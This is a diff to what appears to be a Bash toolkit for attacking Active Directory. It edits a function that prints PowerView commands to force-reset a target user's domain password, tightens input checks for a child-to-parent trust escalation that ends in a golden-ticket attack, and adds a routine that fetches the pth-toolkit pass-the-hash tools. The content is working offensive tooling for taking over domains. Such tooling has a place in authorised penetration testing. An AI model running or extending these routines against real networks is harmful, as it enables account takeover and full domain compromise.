@@ -354,19 +354,26 @@ perform_change_password_powerview() {
 }
 
 change_password_powerview() {
+    local create_cred=true
     if [[ -z "$domain" ]] || [[ -z "$username" ]] || [[ -z "$password" ]]; then
-        echo "Domain, username, and password must be set before running"
-        return 1
+        echo "Domain, username, and password must be set before running" 
+        echo "Assuming this is your intention"       
+        create_cred=false
     fi
     if [[ -z "$target_username" ]] || [[ -z "$target_password" ]]; then
         echo "You need to set the target username and password."
         return 1
     fi
     download_powerview
-    echo "\$SecPassword = ConvertTo-SecureString '$password' -AsPlainText -Force"
-    echo "\$Cred = New-Object System.Management.Automation.PSCredential('$domain\\$username', \$SecPassword)"
-    echo "\$UserPassword = ConvertTo-SecureString '$target_password' -AsPlainText -Force"
-    echo "Set-DomainUserPassword -Identity $target_username -AccountPassword \$UserPassword -Credential \$Cred"
+    if [[ $create_cred == true ]]; then
+        echo "\$SecPassword = ConvertTo-SecureString '$password' -AsPlainText -Force"
+        echo "\$Cred = New-Object System.Management.Automation.PSCredential('$domain\\$username', \$SecPassword)"
+        echo "\$UserPassword = ConvertTo-SecureString '$target_password' -AsPlainText -Force"
+        echo "Set-DomainUserPassword -Identity $target_username -AccountPassword \$UserPassword -Credential \$Cred"
+    else
+        echo "\$UserPassword = ConvertTo-SecureString '$target_password' -AsPlainText -Force"
+        echo "Set-DomainUserPassword -Identity $target_username -AccountPassword \$UserPassword"
+    fi
 }
 
 #change password using samba net
@@ -916,6 +923,10 @@ perform_child_to_parent_trust() {
         echo "Username, domain not set"
         return 1
     fi
+    if [[ -z $domain_fqdn ]]; then
+        echo "Domain FQDN not set"
+        return 1
+    fi
     if [[ -z $password ]] && [[ -z $ntlm_hash ]]; then
         echo "Password or NTLM hash not set"
         return 1
@@ -945,4 +956,9 @@ perform_child_to_parent_trust() {
     echo "Target Username: $target_username"
     perform_golden_ticket
 
+}
+
+download_pth_toolkit() {
+    local url="https://github.com/byt3bl33d3r/pth-toolkit/archive/refs/heads/master.zip"
+    download_git_masterzip $url "pth-toolkit"    
 }
